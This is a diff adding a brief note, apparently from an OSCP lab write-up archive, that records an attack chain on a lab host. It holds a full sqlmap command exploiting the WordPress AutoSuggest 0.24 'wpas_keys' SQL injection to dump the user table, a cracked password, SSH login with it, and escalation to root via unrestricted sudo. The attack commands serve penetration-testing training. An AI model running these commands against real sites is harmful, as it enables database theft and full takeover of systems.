@@ -1,0 +1,21 @@
+# command
+
+> Imported from `/tmp/opencode/htb_archives/oscp/OSCP Writeups/lab/10.11.1.251/command.txt`
+> Category: `misc`
+
+WordPress Plugin AutoSuggest 0.24 - 'wpas_keys' SQL Injection
+
+sqlmap -u "http://10.1.1.51/wp/wp-content/plugins/wp-autosuggest/autosuggest.php?wpas_action=query&wpas_keys=1" -p wpas_keys --technique BT --dbms MYSQL --risk 3 --level 5 -D wordpress -T wp_users --tamper space2comment --dump
+
+wp_users: 
+admin:monkey
+
+ssh sean@10.11.1.251
+pass: monkey
+
+sudo -l
+
+User sean may run the following commands on sean:
+    (ALL : ALL) ALL
+
+sudo su
